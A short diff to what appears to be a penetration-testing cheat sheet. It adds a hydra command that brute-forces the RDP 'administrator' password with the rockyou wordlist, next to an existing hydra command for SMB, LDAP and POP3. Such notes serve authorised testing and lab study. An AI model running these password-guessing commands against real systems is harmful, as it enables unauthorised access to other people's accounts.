@@ -17,6 +17,9 @@
 
 The trick here is to separately set the IP and PATH
 
+### RDP
+`hydra -t 1 -V -f -l administrator -P rockyou.txt rdp://$ip`
+
 ### SMB, LDAP, POP3
 `hydra -L users.txt -P rockyou.txt $ip smb/ldap2/pop3 -V -f`
 
